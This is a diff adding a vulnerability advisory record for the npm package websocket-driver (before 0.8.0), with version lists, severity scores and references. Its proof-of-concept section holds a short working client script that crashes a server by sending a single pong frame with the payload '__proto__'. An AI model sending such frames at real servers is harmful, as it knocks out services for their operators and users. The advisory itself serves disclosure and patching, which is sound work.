@@ -1,0 +1,141 @@
+advisory_id: GHSA-9g4r-f5gq-qjrr
+datasource_id: github_osv/GHSA-9g4r-f5gq-qjrr
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-9g4r-f5gq-qjrr/GHSA-9g4r-f5gq-qjrr.json
+aliases:
+  - CVE-2026-140005
+summary: |
+  websocket-driver: Denial of service triggered by client sending a single pong frame
+  ### Summary
+
+  An unauthenticated remote client can trigger an instant crash and denial of service by sending a WebSocket pong frame with specific content.
+
+  ### Details
+
+  This library lets a WebSocket connection send a ping frame to the remote peer and register a callback for when the corresponding pong frame is received. These callbacks are stored in a JavaScript object and indexed on the ping message content. This means the remote peer can invoke Object properties by sending a pong frame whose payload is the name of an Object method, for example `hasOwnProperty`. If the message names a field whose value is not a function, and the local peer never sent a ping with that content, then the local peer will attempt to call a non-function value, producing an error that crashes the process on Node.js v22 and below.
+
+  ### Proof of concept
+
+  Given a server running `websocket-driver`:
+
+  ```js
+  const net = require('net')
+  const ws = require('websocket-driver')
+
+  let server = net.createServer((conn) => {
+    let driver = ws.server()
+
+    driver.on('connect', () => {
+      if (ws.isWebSocket(driver)) driver.start()
+    })
+
+    driver.on('close', () => conn.end())
+    conn.pipe(driver.io).pipe(conn)
+  })
+
+  server.listen(8000)
+  ```
+
+  A client can connect and send a single pong frame with content `__proto__`. This will cause the server to crash.
+
+  ```js
+  const net = require('net')
+  const ws = require('websocket-driver')
+
+  let driver = ws.client('ws://127.0.0.1:8000/')
+  let tcp = net.connect(8000, '127.0.0.1')
+  tcp.pipe(driver.io).pipe(tcp)
+
+  tcp.on('connect', () => {
+    driver.start()
+    driver.pong('__proto__')
+  })
+  ```
+
+  The client can also cause the server to invoke any other Object method, for example `hasOwnProperty`, as an unbound function with no arguments. To the best of our knowledge, none of the built-in Object methods have any destructive effects other than to throw an exception if called incorrectly.
+
+  ### Impact
+
+  Users running a server using `websocket-driver` to handle WebSocket connections are vulnerable to denial of service triggered by a single frame sent by an unauthenticated client. The only known mitigation is to upgrade to a patched release.
+impacted_packages:
+  - purl: pkg:npm/websocket-driver
+    affected_versions: vers:npm/<0.8.0
+    fixed_versions: vers:npm/0.8.0
+    affected_packages:
+      - pkg:npm/websocket-driver@0.1.0
+      - pkg:npm/websocket-driver@0.2.0
+      - pkg:npm/websocket-driver@0.2.1
+      - pkg:npm/websocket-driver@0.2.2
+      - pkg:npm/websocket-driver@0.3.0
+      - pkg:npm/websocket-driver@0.3.1
+      - pkg:npm/websocket-driver@0.3.2
+      - pkg:npm/websocket-driver@0.3.3
+      - pkg:npm/websocket-driver@0.3.4
+      - pkg:npm/websocket-driver@0.3.5
+      - pkg:npm/websocket-driver@0.3.6
+      - pkg:npm/websocket-driver@0.4.0
+      - pkg:npm/websocket-driver@0.5.0
+      - pkg:npm/websocket-driver@0.5.1
+      - pkg:npm/websocket-driver@0.5.2
+      - pkg:npm/websocket-driver@0.5.3
+      - pkg:npm/websocket-driver@0.5.4
+      - pkg:npm/websocket-driver@0.6.0
+      - pkg:npm/websocket-driver@0.6.1
+      - pkg:npm/websocket-driver@0.6.2
+      - pkg:npm/websocket-driver@0.6.3
+      - pkg:npm/websocket-driver@0.6.4
+      - pkg:npm/websocket-driver@0.6.5
+      - pkg:npm/websocket-driver@0.7.0
+      - pkg:npm/websocket-driver@0.7.1
+      - pkg:npm/websocket-driver@0.7.3
+      - pkg:npm/websocket-driver@0.7.4
+      - pkg:npm/websocket-driver@0.7.5
+    fixed_packages:
+      - pkg:npm/websocket-driver@0.8.0
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/faye/websocket-driver-node
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/faye/websocket-driver-node
+        commit: b47e6e50dd13535d4d44debe367361e3af39eb82
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '7.5'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-9g4r-f5gq-qjrr/GHSA-9g4r-f5gq-qjrr.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-248
+  - CWE-754
+references:
+  - url: https://github.com/faye/websocket-driver-node
+    reference_type:
+    reference_id:
+  - url: https://github.com/faye/websocket-driver-node/commit/b47e6e50dd13535d4d44debe367361e3af39eb82
+    reference_type:
+    reference_id:
+  - url: https://github.com/faye/websocket-driver-node/security/advisories/GHSA-9g4r-f5gq-qjrr
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-140005
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-12-01 18:19:11+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '6.8'
+  risk_score: '3.4'
